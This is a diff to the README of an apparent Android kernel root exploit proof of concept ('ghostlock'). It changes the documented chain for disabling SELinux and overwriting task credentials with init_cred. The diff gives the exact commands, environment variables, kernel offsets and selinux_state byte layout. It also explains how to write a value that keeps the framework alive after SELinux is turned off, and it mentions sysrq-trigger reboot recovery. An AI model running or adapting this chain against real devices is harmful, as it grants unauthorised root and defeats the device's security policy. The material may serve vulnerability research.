@@ -50,20 +50,52 @@ S=$(./ghostlock --fit)                      # e.g. 0x247b000000
 ## Chain
 
 ```sh
-# 1. SELinux -> permissive by zeroing selinux_state (0x31b6000).
+# 1. SELinux -> permissive, leaving selinux_state.initialized intact.
 #    Skipping this still lands uid 0, but the process ends up in the kernel
 #    domain and is denied capability{setuid,setgid} and fd{use}, so it can
 #    neither change its uid nor print anything.
-KASLR_SLIDE=$S STACK_ZERO_WRITE=1 STACK_TARGET_OFF=0x31b6000 \
-  ./ghostlock --stack-probe
+KASLR_SLIDE=$S STACK_PARENT_WRITE=1 STACK_VALUE_OFF=0x2a20000 \
+  STACK_TARGET_OFF=0x31b6000 ./ghostlock --stack-probe
 
 # 2. task->cred = init_cred
 KASLR_SLIDE=$S ./ghostlock --root-write 'id'
 ```
 
-Zeroing eight bytes at `selinux_state` covers the `enforcing` field whether it
-sits at `+0` or `+1`; this build has `CONFIG_SECURITY_SELINUX_DISABLE` off, so
-do not rely on the field offset from a build where it is on.
+Step 1 writes a *value*, not zero, because `selinux_state` is:
+
+```
++0 disabled   +1 enforcing   +2 checkreqprot   +3 initialized   +4 policycap[6]
+```
+
+`initialized` must stay non-zero (see below), and `enforcing` must be zero. For a
+kernel address that means bytes 0 and 1 are zero and byte 3 is not — a
+64K-aligned image offset, since `KIMAGE_TEXT_BASE + slide` is itself 64K-aligned.
+`0x2a20000` is inside `__log_buf`, so the collateral store that the parent-write
+shape performs only dirties the kernel log. `STACK_VALUE_OFF` takes the value as
+an image offset so it follows the slide; a fixed absolute address cannot.
+
+## Why not just zero `selinux_state`
+
+Zeroing eight bytes at `selinux_state` also clears `initialized`, and that takes
+the framework down about ten minutes later:
+
+```
+SELinux: security_sid_to_context_core: called before initial load_policy on unknown SID 1403
+binder: 4287:4287 transaction failed 29201/-22, size 88-0 line 3250
+```
+
+binder converts the sender's SID to a context string for every transaction that
+crosses a security boundary; with `initialized` false that conversion returns
+`-EINVAL`, so every such transaction fails, `system_server` and `zygote64` die,
+and the panel goes black while the kernel keeps running. Property service also
+stops authorising `sys.powerctl`, so `adb reboot`, `/system/bin/reboot` and
+`svc power reboot` all fail — recover with the power button (~12 s) or, while a
+root session is still alive, `echo b > /proc/sysrq-trigger`.
+
+With the value write above, `initialized` stays set, the policy engine keeps
+working and the framework survives: `enforce` reads 0, `dmesg` shows no
+`initial load_policy` errors, and `system_server` / `zygote64` stay up with no
+binder failures.
 
 ## Do not use `STACK_CHILD_TARGET` here
 
@@ -82,35 +114,6 @@ cd poc && make          # API=35 by default, override with make API=34
 Two build fixes were needed and are in this branch: `SRCS` was missing
 `src/core/kstack.c`, and the prebuilt toolchain path was hardcoded to
 `linux-x86_64`.
-
-## Side effect: the framework dies after a while
-
-Zeroing eight bytes at `selinux_state` clears more than `enforcing`. The same
-word holds `checkreqprot`, `initialized` and `policycap[]`, and clearing
-`initialized` makes the kernel believe no policy was ever loaded:
-
-```
-SELinux: security_sid_to_context_core: called before initial load_policy on unknown SID 1403
-binder: 4287:4287 transaction failed 29201/-22, size 88-0 line 3250
-```
-
-From there binder rejects transactions, `system_server` and `zygote64` die, and
-the panel goes black while the kernel keeps running — adbd is still up and
-`ps` still shows ~780 processes, so the device looks dead but is not.
-
-Two consequences worth knowing:
-
-- **Software reboot stops working.** Property service can no longer evaluate
-  `sys.powerctl`, so `adb reboot`, `/system/bin/reboot` and `svc power reboot`
-  all fail. Recover with the power button (hold ~12 s) or, while a root session
-  is still alive, `echo b > /proc/sysrq-trigger`.
-- **A root session is a short window.** Measured on this unit: last chain run
-  at 22:20, framework dead by 22:31. Do what you need and reboot; do not leave
-  the device sitting in this state.
-
-There is no way to write only the `enforcing` byte here — the primitive stores a
-full 8 bytes, and the value it can store is an address, so the neighbouring
-fields cannot be preserved.
 
 ## Non-persistent
 
